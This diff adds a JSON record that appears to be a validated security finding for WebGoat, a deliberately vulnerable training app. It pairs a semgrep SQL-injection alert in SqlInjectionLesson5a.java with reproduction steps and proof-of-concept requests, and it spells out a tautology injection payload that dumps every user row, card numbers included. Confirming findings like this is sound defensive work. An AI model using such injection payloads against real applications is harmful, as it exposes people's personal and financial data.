@@ -1,0 +1,37 @@
+{
+  "target": "webgoat",
+  "finding": {
+    "finding_id": "47e9e46c-ecf8-4283-a866-11199bf4dd0d",
+    "tool": "semgrep",
+    "rule_id": "java.lang.security.audit.formatted-sql-string",
+    "cwe": "CWE-89",
+    "file": "src/main/java/org/owasp/webgoat/lessons/sqlinjection/introduction/SqlInjectionLesson5a.java",
+    "start_line": 52,
+    "end_line": 52
+  },
+  "steps": [
+    "Start WebGoat v2026.5 locally and register a user at /WebGoat/registration, which logs you in.",
+    "Send POST /WebGoat/SqlInjection/assignment5a with account=Smith', operator=or and injection='1'='1. The three are joined into the last_name of the query that SqlInjectionLesson5a.java builds at lines 47 and 48 and runs at line 52.",
+    "The query becomes SELECT * FROM user_data WHERE first_name = 'John' and last_name = 'Smith' or '1'='1', so the answer lists every row of user_data, such as Jane Plane's card 333498703333, not only John Smith's."
+  ],
+  "poc": {
+    "requests": [
+      {
+        "method": "POST",
+        "path": "/WebGoat/register.mvc",
+        "form": {
+          "username": "poc{{nonce}}",
+          "password": "sievepoc",
+          "matchingPassword": "sievepoc",
+          "agree": "agree"
+        }
+      },
+      {
+        "method": "POST",
+        "path": "/WebGoat/SqlInjection/assignment5a",
+        "form": {"account": "Smith'", "operator": "or", "injection": "'1'='1"}
+      }
+    ],
+    "success": {"status": 200, "body_contains": "333498703333"}
+  }
+}
